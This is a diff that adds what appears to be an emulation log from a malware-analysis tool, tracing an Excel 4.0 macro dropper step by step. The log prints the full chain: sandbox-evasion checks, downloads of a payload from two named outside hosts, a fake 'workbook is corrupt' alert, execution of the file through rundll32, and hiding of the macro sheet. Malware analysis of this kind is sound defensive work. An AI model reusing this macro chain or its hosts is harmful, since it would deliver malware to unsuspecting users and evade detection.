@@ -1,0 +1,27 @@
+DOC:document                                     , Load              , opened Excel 97-2003 workbook (.xls); container: CFB compound file
+DOC:document                                     , Load              , XLM workbook loaded; entry point: zPQG5XJvCE!K1
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: zPQG5XJvCE!K1
+XLM:K1                                           , FullEvaluation    , FORMULA("=IF(GET.WORKSPACE(13)<770, CLOSE(FALSE),)",L1)
+XLM:K3                                           , FullEvaluation    , FORMULA("=IF(GET.WORKSPACE(14)<381, CLOSE(FALSE),)",L3)
+XLM:K4                                           , FullEvaluation    , FORMULA("=IF(GET.WORKSPACE(19),,CLOSE(TRUE))",L4)
+XLM:K5                                           , FullEvaluation    , FORMULA("=IF(GET.WORKSPACE(42),,CLOSE(TRUE))",L5)
+XLM:K6                                           , FullEvaluation    , FORMULA("=IF(ISNUMBER(SEARCH(""Windows"",GET.WORKSPACE(1))), ,CLOSE(TRUE))",L6)
+XLM:K8                                           , FullEvaluation    , FORMULA("=CALL(""urlmon"",""URLDownloadToFileA"",""JJCCJJ"",0,""https://studyshine.in/wp-cryn.php"",""c:\Users\Public\bwep5ef.html"",0,0)",L8)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"https://studyshine.in/wp-cryn.php","c:\Users\Public\bwep5ef.html",0,0) -> 0 [PartialEvaluation]
+XLM:K9                                           , FullEvaluation    , FORMULA("=IF(R[-1]C<0,CALL(""urlmon"",""URLDownloadToFileA"",""JJCCJJ"",0,""https://arturkauf.pl/wp-cryn.php"",""c:\Users\Public\bwep5ef.html"",0,0),)",L9)
+XLM:K10                                          , FullEvaluation    , FORMULA("=ALERT(""The workbook cannot be opened or repaired by Microsoft Excel because it's corrupt."",2)",L10)
+XLM:K11                                          , FullEvaluation    , FORMULA("=CALL(""Shell32"",""ShellExecuteA"",""JJCCCJJ"",0,""open"",""C:\Windows\system32\rundll32.exe"",""c:\Users\Public\bwep5ef.html,DllRegisterServer"",0,5)",L11)
+WINRT                                            , CallDLL           , shell32.ShellExecuteA(0,"open","C:\Windows\system32\rundll32.exe","c:\Users\Public\bwep5ef.html,DllRegisterServer",0,5) -> 0 [PartialEvaluation]
+XLM:K13                                          , FullEvaluation    , FORMULA("=CLOSE(FALSE)",L13)
+XLM:K14                                          , PartialEvaluation , WORKBOOK.HIDE("zPQG5XJvCE",true)
+XLM:K15                                          , FullEvaluation    , GOTO(zPQG5XJvCE!L1)
+XLM:L1                                           , FullEvaluation    , IF(GET.WORKSPACE(13)<770,CLOSE(FALSE),)
+XLM:L3                                           , FullEvaluation    , IF(GET.WORKSPACE(14)<381,CLOSE(FALSE),)
+XLM:L4                                           , FullEvaluation    , IF(GET.WORKSPACE(19),,CLOSE(TRUE))
+XLM:L5                                           , FullEvaluation    , IF(GET.WORKSPACE(42),,CLOSE(TRUE))
+XLM:L6                                           , FullEvaluation    , IF(ISNUMBER(SEARCH("Windows",GET.WORKSPACE(1))),,CLOSE(TRUE))
+XLM:L8                                           , HostAction        , CALL("urlmon","URLDownloadToFileA","JJCCJJ",0,"https://studyshine.in/wp-cryn.php","c:\Users\Public\bwep5ef.html",0,0)
+XLM:L9                                           , FullEvaluation    , IF(R[-1]C<0,CALL("urlmon","URLDownloadToFileA","JJCCJJ",0,"https://arturkauf.pl/wp-cryn.php","c:\Users\Public\bwep5ef.html",0,0),)
+XLM:L10                                          , HostAction        , ALERT("The workbook cannot be opened or repaired by Microsoft Excel because it's corrupt.",2)
+XLM:L11                                          , HostAction        , CALL("Shell32","ShellExecuteA","JJCCCJJ",0,"open","C:\Windows\system32\rundll32.exe","c:\Users\Public\bwep5ef.html,DllRegisterServer",0,5)
+XLM:L13                                          , End               , CLOSE(FALSE)
